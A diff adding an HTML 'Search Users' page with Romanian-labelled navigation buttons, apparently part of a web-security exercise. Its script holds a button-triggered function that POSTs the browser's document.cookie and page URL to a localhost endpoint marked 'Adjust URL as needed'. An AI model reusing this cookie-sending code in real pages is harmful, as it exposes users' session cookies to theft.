@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Search Users</title>
+    <!-- Tailwind CSS CDN -->
+    <link href="https://cdn.jsdelivr.net/npm/tailwindcss@2.2.19/dist/tailwind.min.css" rel="stylesheet">
+</head>
+<body class="bg-gray-100 font-sans h-screen flex justify-center items-center">
+
+    <div class="container mx-auto p-6 max-w-4xl text-center bg-white rounded-lg shadow-md mt-10">
+        <h1 class="text-3xl font-bold text-gray-800 mb-6">Search Users</h1>
+
+        <!-- Search Form -->
+        <form class="search-form mb-6" action="/cauta" method="GET">
+            <div class="flex flex-col sm:flex-row sm:space-x-4 mb-4">
+                <input 
+                    type="text" 
+                    name="q" 
+                    placeholder="Search users..." 
+                    class="w-full sm:w-4/5 px-4 py-2 mb-4 sm:mb-0 border rounded-lg shadow-sm focus:outline-none focus:ring-2 focus:ring-blue-500"
+                >
+                <button 
+                    type="submit" 
+                    class="w-full sm:w-auto px-6 py-2 bg-blue-600 text-white font-medium rounded-lg hover:bg-blue-700 focus:outline-none focus:ring-2 focus:ring-blue-500">
+                    Search
+                </button>
+            </div>
+        </form>
+
+        <div class="flex justify-center space-x-4 mb-6">
+            <button 
+                onclick="window.location.href='/register'" 
+                class="px-6 py-2 bg-blue-600 text-white font-medium rounded-lg hover:bg-blue-700 focus:outline-none focus:ring-2 focus:ring-blue-500">
+                Add New User
+            </button>
+
+            <button 
+                type="button" 
+                onclick="sendDataToServer()" 
+                class="px-6 py-2 bg-green-700 text-white font-medium rounded-lg hover:bg-green-800 focus:outline-none focus:ring-2 focus:ring-green-500">
+                Trimite
+            </button>
+
+            <button 
+                onclick="window.location.href='/login'" 
+                class="px-6 py-2 bg-blue-600 text-white font-medium rounded-lg hover:bg-blue-700 focus:outline-none focus:ring-2 focus:ring-blue-500">
+                Autentificare
+            </button>
+
+            <button 
+                onclick="window.location.href='/account'" 
+                class="px-6 py-2 bg-blue-600 text-white font-medium rounded-lg hover:bg-blue-700 focus:outline-none focus:ring-2 focus:ring-blue-500">
+                Contul meu
+            </button>
+
+            <button 
+                onclick="window.location.href='/private'" 
+                class="px-6 py-2 bg-indigo-600 text-white font-medium rounded-lg hover:bg-indigo-700 focus:outline-none focus:ring-2 focus:ring-indigo-500">
+                Acceseaza secitiunea privata
+            </button>
+        </div>
+    </div>
+
+    <script>
+        function sendDataToServer() {
+            fetch("http://localhost:5000/api/date", {  // Adjust URL as needed
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    data: document.cookie,         // Example: browser cookies
+                    pageUrl: window.location.href  // Current page URL
+                })
+            })
+            .then(response => response.text())
+            .then(data => {
+                console.log("Date trimise:", data);
+                alert("Datele au fost trimise cu succes!");
+            })
+            .catch(error => console.error("Eroare la trimiterea datelor:", error));
+        }
+    </script>
+
+</body>
+</html>
